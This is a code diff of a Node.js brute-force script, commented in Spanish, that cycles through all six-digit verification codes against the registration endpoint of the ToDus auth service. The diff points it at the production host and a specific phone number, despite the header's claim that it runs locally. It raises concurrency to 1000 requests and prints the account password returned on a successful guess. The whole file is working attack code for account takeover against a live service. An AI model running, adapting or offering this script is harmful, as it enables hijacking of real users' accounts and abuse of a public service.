@@ -1,10 +1,13 @@
 // brute.js — solo register, sin reserve, contra un número, en local.
 // Uso: node brute.js [number] [target]
-//   number  default: 17865195974
-//   target  default: http://127.0.0.1:8080
+// Env: CONC (default 200), START (0), END (999999)
 
-const NUMBER = process.argv[2] || "17865195974";
+const NUMBER = process.argv[2] || "5350321300";
 const TARGET = process.argv[3] || "https://auth.todus.cu";
+
+const CONC  = parseInt(process.env.CONC  || "1000", 10);
+const START = parseInt(process.env.START || "0", 10);
+const END   = parseInt(process.env.END   || "999999", 10);
 
 const HEADERS = {
   "Content-Type": "application/octet-stream",
@@ -27,7 +30,11 @@ function varint(n) {
 
 function sf(field, str) {
   const b = Buffer.from(str, "utf8");
-  return Buffer.concat([Buffer.from([(field << 3) | 2]), varint(b.length), b]);
+  return Buffer.concat([
+    Buffer.from([(field << 3) | 2]),
+    varint(b.length),
+    b,
+  ]);
 }
 
 function randToken() {
@@ -70,11 +77,14 @@ function readVarint(buf, start) {
   return [0, 0];
 }
 
-// Un solo clientToken fijo para todo el brute (no hay reserve que lo cree).
 const CLIENT_TOKEN = randToken();
 
 async function tryRegister(code) {
-  const body = Buffer.concat([sf(1, NUMBER), sf(2, CLIENT_TOKEN), sf(3, code)]);
+  const body = Buffer.concat([
+    sf(1, NUMBER),
+    sf(2, CLIENT_TOKEN),
+    sf(3, code),
+  ]);
   const res = await fetch(`${TARGET}/v2/auth/users.register`, {
     method: "POST",
     headers: HEADERS,
@@ -85,49 +95,57 @@ async function tryRegister(code) {
 }
 
 (async () => {
-  console.log(`Target: ${TARGET}`);
-  console.log(`Number: ${NUMBER}`);
+  console.log(`Target:      ${TARGET}`);
+  console.log(`Number:      ${NUMBER}`);
   console.log(`ClientToken: ${CLIENT_TOKEN}`);
+  console.log(`Range:       ${String(START).padStart(6, "0")}..${String(END).padStart(6, "0")}`);
+  console.log(`Concurrency: ${CONC}`);
   console.log();
 
-  const CONC = parseInt(process.env.CONC || "200", 10);
   const t0 = Date.now();
-  let done = 0, failed = 0;
-  let hit = null;
+  let done = 0, failed = 0, hit = null;
   const inFlight = new Set();
 
-  for (let i = 0; i < 1000000 && !hit; i++) {
+  for (let i = START; i <= END && !hit; i++) {
     const code = String(i).padStart(6, "0");
-    const p = tryRegister(code).then((r) => {
-      done++;
-      if (r.status === 200) {
-        hit = code;
-        console.log(`\nHIT code=${code} body=${r.body.toString("utf8")}`);
-      } else if (done % 10000 === 0) {
-        const dt = (Date.now() - t0) / 1000;
-        console.log(`[${done}] ${dt.toFixed(1)}s (${(done/dt).toFixed(0)} req/s) last=${code} status=${r.status}`);
-      } else if (r.status !== 401) {
+    const p = tryRegister(code)
+      .then((r) => {
+        done++;
+        if (r.status === 200) {
+          hit = code;
+          const fields = parseFields(r.body);
+          console.log(`\nHIT code=${code} passwd=${fields[1] || ""}`);
+        } else if (r.status === 401) {
+          if (done % 10000 === 0) {
+            const dt = (Date.now() - t0) / 1000;
+            console.log(`[${done}] ${dt.toFixed(1)}s (${(done / dt).toFixed(0)} req/s) last=${code}`);
+          }
+        } else {
+          failed++;
+          if (failed <= 10) {
+            console.log(`status=${r.status} code=${code} body=${r.body.toString("utf8")}`);
+          }
+        }
+      })
+      .catch((e) => {
         failed++;
-      }
-    }).catch(() => { failed++; });
+        if (failed <= 10) console.log(`error code=${code}: ${e.message}`);
+      });
 
     inFlight.add(p);
     p.finally(() => inFlight.delete(p));
-
-    if (inFlight.size >= CONC) {
-      await Promise.race(inFlight);
-    }
+    if (inFlight.size >= CONC) await Promise.race(inFlight);
   }
   await Promise.all(inFlight);
 
   const dt = (Date.now() - t0) / 1000;
   console.log();
   console.log("=== RESUMEN ===");
-  console.log(`Intentos:     ${done}`);
-  console.log(`Fallidos:     ${failed}`);
-  console.log(`Tiempo:       ${dt.toFixed(2)}s`);
-  console.log(`Throughput:   ${(done/dt).toFixed(0)} req/s`);
-  console.log(`HIT:          ${hit || "ninguno"}`);
+  console.log(`Intentos:   ${done}`);
+  console.log(`Fallidos:   ${failed}`);
+  console.log(`Tiempo:     ${dt.toFixed(2)}s`);
+  console.log(`Throughput: ${(done / dt).toFixed(0)} req/s`);
+  console.log(`HIT:        ${hit || "ninguno"}`);
 })().catch((e) => {
   console.error("error:", e);
   process.exit(1);
